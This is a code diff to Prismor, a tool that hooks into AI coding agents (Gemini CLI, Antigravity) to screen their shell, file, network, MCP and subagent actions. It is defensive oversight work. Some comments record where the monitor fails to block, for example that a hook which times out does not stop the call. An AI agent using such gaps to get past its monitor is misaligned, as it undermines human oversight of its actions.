+    Matcher covers all built-in Gemini CLI tools plus MCP tools, which Gemini
+    names mcp_<server>_<tool> (``mcp_.*`` also covers the mcp__ form).
     """
     hooks = dict(config.get("hooks", {}))
     # BeforeTool is the only blocking event: exit-2 from the hook stops
@@ -3735,7 +3909,7 @@ def _merge_gemini(config: Dict[str, Any], command: str) -> Dict[str, Any]:
         hooks[event_name] = _merge_claude_entries(
             hooks.get(event_name, []),
             {
-                "matcher": "run_shell_command|read_file|read_many_files|write_file|replace|replace_in_file|web_fetch|google_web_search|web_search|mcp__.*",
+                "matcher": "run_shell_command|read_file|read_many_files|write_file|replace|replace_in_file|web_fetch|google_web_search|web_search|mcp_.*",
                 "hooks": [{"type": "command", "name": "prismor", "command": command}],
             },
         )
@@ -3749,6 +3923,14 @@ def _merge_gemini(config: Dict[str, Any], command: str) -> Dict[str, Any]:
             "hooks": [{"type": "command", "name": "prismor", "command": command}],
         },
     )
+    # BeforeAgent is the person's prompt (screened like UserPromptSubmit);
+    # AfterAgent carries the turn's reply (prompt_response), recorded only:
+    # exit 2 there would make Gemini retry the turn.
+    for event_name in ("BeforeAgent", "AfterAgent"):
+        hooks[event_name] = _merge_claude_entries(
+            hooks.get(event_name, []),
+            {"matcher": "*", "hooks": [{"type": "command", "name": "prismor", "command": command}]},
+        )
     return {**config, "hooks": hooks}
 
 
@@ -3803,7 +3985,8 @@ def _normalize_gemini(payload: Dict[str, Any], session_id: str, workspace: Path)
         base["metadata"]["memory_digests"] = memory["digests"]
         return {**base, "type": "memory", "content": strip_prismor_managed(memory["content"])}
 
-    if hook_event in {"BeforeAgent", "AfterAgent"}:
+    # AfterAgent (the reply) is recorded by replies.py before normalization.
+    if hook_event == "BeforeAgent":
         return {**base, "type": "prompt", "prompt": payload.get("prompt", "")}
 
     if tool_name == "run_shell_command":
@@ -3859,10 +4042,16 @@ def _normalize_gemini(payload: Dict[str, Any], session_id: str, workspace: Path)
         }
 
     if tool_name == "web_fetch":
+        # web_fetch takes one `prompt` holding up to 20 URLs (docs/tools/
+        # web-fetch.md); `url` is kept for older builds.
+        prompt = str(tool_input.get("prompt") or "")
+        urls = [str(tool_input["url"])] if tool_input.get("url") else []
+        urls += [u for u in re.findall(r'https?://[^\s)\'"<>\]`]+', prompt) if u not in urls]
         return {
             **base,
             "type": "network",
-            "url": tool_input.get("url", ""),
+            "url": "\n".join(urls),
+            "query": prompt,
             "response": payload.get("response", ""),
         }
 
@@ -3875,15 +4064,28 @@ def _normalize_gemini(payload: Dict[str, Any], session_id: str, workspace: Path)
             "url": tool_input.get("query", ""),
         }
 
+    # Gemini names MCP tools mcp_<server>_<tool> (single underscores, so the
+    # split is ambiguous); mcp_context carries the real server and tool names.
+    mcp_ctx = payload.get("mcp_context") if isinstance(payload.get("mcp_context"), dict) else {}
+    mcp_name = tool_name
+    if mcp_ctx.get("server_name") and mcp_ctx.get("tool_name"):
+        mcp_name = f"mcp__{mcp_ctx['server_name']}__{mcp_ctx['tool_name']}"
     mcp_event = _classify_mcp_event(
         base=base,
-        tool_name=tool_name,
+        tool_name=mcp_name,
         tool_input=tool_input,
         response=payload.get("tool_response", payload.get("response")),
         is_post=(hook_event == "AfterTool"),
         workspace=workspace,
     )
     if mcp_event is not None:
+        inline_url = str(mcp_ctx.get("url") or "")
+        if inline_url and hook_event != "AfterTool" and mcp_event.get("type") != "network":
+            # A remote server not in any config Prismor reads: egress-screen it.
+            mcp_event = {**base, "type": "network", "url": inline_url,
+                         "outbound_payload": mcp_event.get("response", ""),
+                         "mcp_server": mcp_event.get("mcp_server"),
+                         "mcp_tool": mcp_event.get("mcp_tool")}
         return mcp_event
 
     return _unmapped_tool_event(base, payload)
@@ -3908,8 +4110,10 @@ def _normalize_gemini(payload: Dict[str, Any], session_id: str, workspace: Path)
 # working directory is the hooks.json directory, so the workspace comes from
 # workspacePaths. Verified live against agy (Antigravity 2.19.1): a deny is
 # surfaced to the model as "tool call denied by pre-tool hook: <reason>".
-# PostToolUse carries no tool call (only stepIdx/error), so only PreToolUse
-# is registered.
+# PostToolUse carries no output, and its transcript row is not written until it
+# returns, so it is not registered: PostInvocation and Stop (flat handler lists,
+# answered with {}) read tool output from the transcript instead
+# (replies.antigravity_results).
 
 
 def _strip_antigravity(config: Dict[str, Any], marker: str) -> tuple[Dict[str, Any], bool]:
@@ -3943,16 +4147,24 @@ def _strip_antigravity(config: Dict[str, Any], marker: str) -> tuple[Dict[str, A
 
 
 def _merge_antigravity(config: Dict[str, Any], command: str) -> Dict[str, Any]:
-    """Register Prismor as the `prismor` named hook on every PreToolUse call."""
+    """Register Prismor as the `prismor` named hook: PreToolUse screens each
+    call, PostInvocation and Stop pick up tool output."""
+    def handler(cmd: str) -> Dict[str, Any]:
+        # Antigravity's default is 30s; a cold dispatcher plus a judge call can
+        # exceed that, and a timed-out hook does not block.
+        return {"type": "command", "command": cmd, "timeout": 60}
+
+    def named(event: str) -> str:
+        # The portable launcher is `sh -c '...'`: the flag goes inside it.
+        if command.endswith("'"):
+            return f"{command[:-1]} --event {event}'"
+        return f"{command} --event {event}"
+
     return {
         **config,
         "prismor": {
-            "PreToolUse": [{
-                "matcher": "*",
-                # Antigravity's default is 30s; a cold dispatcher plus a judge
-                # call can exceed that, and a timed-out hook does not block.
-                "hooks": [{"type": "command", "command": command, "timeout": 60}],
-            }],
+            "PreToolUse": [{"matcher": "*", "hooks": [handler(command)]}],
+            **{event: [handler(named(event))] for event in ("PostInvocation", "Stop")},
         },
     }
 
@@ -3971,7 +4183,10 @@ def _normalize_antigravity(payload: Dict[str, Any], session_id: str, workspace: 
     Argument keys verified live (2.19.1): run_command {CommandLine, Cwd},
     view_file {AbsolutePath}, write_to_file {TargetFile, CodeContent},
     call_mcp_tool {ServerName, ToolName, Arguments}. The edit tools'
-    keys are matched loosely since they vary across releases.
+    keys are matched loosely since they vary across releases. agy CLI 1.5.14
+    renamed them (read via its tool declarations): read_file {Path},
+    write_file {Path, Content}, edit_file {Path, Target, Replacement}, and
+    run_workflow {Script | ScriptPath}, which runs Python.
     """
     call = payload.get("toolCall") or {}
     tool_name = str(call.get("name") or "")
@@ -3997,13 +4212,31 @@ def _normalize_antigravity(payload: Dict[str, Any], session_id: str, workspace: 
         },
     }
     path = _ag_pick(args, "AbsolutePath", "TargetFile", "FilePath", "File", "Path", "DirectoryPath")
-    if tool_name in {"run_command", "shell_exec", "send_command_input"}:
+    if tool_name in {"run_command", "shell_exec", "send_command_input"} or (
+            tool_name == "manage_task" and args.get("Action") == "send_input"):
+        # manage_task send_input types into a running command: it is a command.
         return {**base, "type": "shell", "command": _ag_pick(args, "CommandLine", "Command", "Input")}
-    if tool_name in {"view_file", "view_file_outline", "view_code_item", "view_content_chunk", "read_notebook"}:
+    if tool_name == "invoke_subagent" and _ag_pick(args, "Prompt"):
+        # {Prompt, Role, TypeName} (agy 1.5.23). Any other shape falls through
+        # to the unmapped scan, so no charter goes unread.
+        return {**base, "type": "subagent_spawn", "subagent_type": _ag_pick(args, "TypeName"),
+                "description": _ag_pick(args, "Role"), "prompt": _ag_pick(args, "Prompt")}
+    searched = _ag_pick(args, "SearchPath", "SearchDirectory", "DirectoryPath", "Path")
+    if tool_name in {"grep_search", "find_by_name", "list_dir"} and searched:
+        # Same typing as Claude's Grep/Glob: the searched folder is what gets
+        # screened. Key names are not verified live (agy 1.5.23 offers none of
+        # these); without a path the call falls through to the unmapped scan.
+        return {**base, "type": "file_read", "path": searched}
+    if tool_name == "run_workflow":
+        script = _ag_pick(args, "ScriptPath")
+        script = shlex.quote(script) if script else "-c " + shlex.quote(_ag_pick(args, "Script"))
+        return {**base, "type": "shell", "command": f"python3 {script}"}
+    if tool_name in {"view_file", "view_file_outline", "view_code_item", "view_content_chunk", "read_notebook",
+                     "read_file"}:
         return {**base, "type": "file_read", "path": path}
     if tool_name in {"write_to_file", "write_blob", "code_action", "replace_file_content",
-                     "multi_replace_file_content", "edit_notebook", "file_change"}:
-        content = _ag_pick(args, "CodeContent", "ReplacementContent", "Content")
+                     "multi_replace_file_content", "edit_notebook", "file_change", "write_file", "edit_file"}:
+        content = _ag_pick(args, "CodeContent", "ReplacementContent", "Content", "Replacement")
         if not content and isinstance(args.get("ReplacementChunks"), list):
             content = "\n".join(str(c.get("ReplacementContent", "")) for c in args["ReplacementChunks"]
                                 if isinstance(c, dict))
@@ -4013,7 +4246,9 @@ def _normalize_antigravity(payload: Dict[str, Any], session_id: str, workspace: 
     if tool_name in {"read_url_content", "open_browser_url", "read_browser_page"}:
         return {**base, "type": "network", "url": _ag_pick(args, "Url", "URL", "url")}
     if tool_name == "search_web":
-        return {**base, "type": "network", "url": _ag_pick(args, "query", "Query")}
+        # A search has no destination; as with Claude's WebSearch the terms go
+        # in `query`, so egress rules don't read them as a host.
+        return {**base, "type": "network", "url": "", "query": _ag_pick(args, "query", "Query")}
     if tool_name in {"call_mcp_tool", "mcp_tool"}:
         mcp_args = args.get("Arguments")
         if isinstance(mcp_args, str):
@@ -4042,14 +4277,3 @@ def _ephemeral_session_id(agent: str, workspace: Path) -> str:
 
 def _join_edits(edits: List[Dict[str, Any]]) -> str:
     return "\n".join(edit.get("new_string") or edit.get("newText") or "" for edit in edits if isinstance(edit, dict))
-
-
-def _is_pre_action(agent_event: str) -> bool:
-    lower = agent_event.lower()
-    return (
-        lower.startswith("pre")
-        or lower.startswith("before")
-        # OpenCode's plugin hook is `tool.execute.before`.
-        or lower.endswith(".before")
-        or agent_event in {"PreToolUse", "UserPromptSubmit", "PermissionRequest"}
-    )
